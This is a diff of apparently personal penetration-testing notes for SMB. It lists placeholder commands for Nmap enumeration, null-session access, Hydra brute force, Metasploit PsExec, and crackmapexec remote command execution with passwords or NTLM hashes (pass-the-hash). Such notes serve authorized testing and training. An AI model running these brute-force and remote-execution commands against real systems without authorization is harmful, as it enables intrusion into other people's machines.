@@ -1,4 +1,9 @@
 # SMB
+SMB Nmap scans:
++ Quick enum: `sudo nmap -sV -p445 --script=smb-enum --script-args=unsafe-1 -T4 <IP>`
++ Vuln: `sudo nmap -sV -p445 --script 'not brute and not dos and smb-*' -vv -d --script-args=unsafe=1 -T4 -oA <subdomain>_smb_vuln <IP>`
++ 
+
 List Shares:
 + `smbmap -H <IP>`
 + `echo exit | smbclient -L \\\\<IP>`
@@ -7,13 +12,14 @@ List Shares:
 NULL Sessions:
 + `smbmap -H <IP>`
 + `rpcclient -U "" -N <IP>`
-+ `smbclient \\\\<IP>\\<Share Name>`
++ `smbclient -L \\\\<IP>\\<Share Name> -U '' -N`
++ `crackmapexec smb <IP> -u '' -p ''`
 
 Scan for vulnerabilities:
 `nmap --script smb-vuln* -p139,445 <IP>`
 
 Full scan:
-`enum4linux -a <IP>
+`enum4linux -a <IP>`
 
 Brute Force:
 `hydra -L <USER_LIST> -P <PASS_LIST> <IP> smb`
@@ -21,4 +27,10 @@ Brute Force:
 PsExec (requires username and password):
 + `msfconsole -q -x "use windows/smb/psexec;set RHOSTS <IP>; set SMBDomain <DOMAIN, I.e. WORKGROUP>;set SMBUser <username>; set SMBPass <password>; run"`
 + `msfconsole -q -x "use windows/smb/psexec;set RHOSTS <IP>; set SMBDomain <DOMAIN>;set SMBUser <username>; set SMBPass <password>; run"`
++ crackmapexec smb -u <username> -p <password> -x <CMD> <IP>
++ crackmapexec smb -u <username> -H <hash> -x '<CMD>' <IP>
+
+Supported hash formats for CrackMapExec:
++ `LMHash:NTHASH`
++ `NTHASH`
 
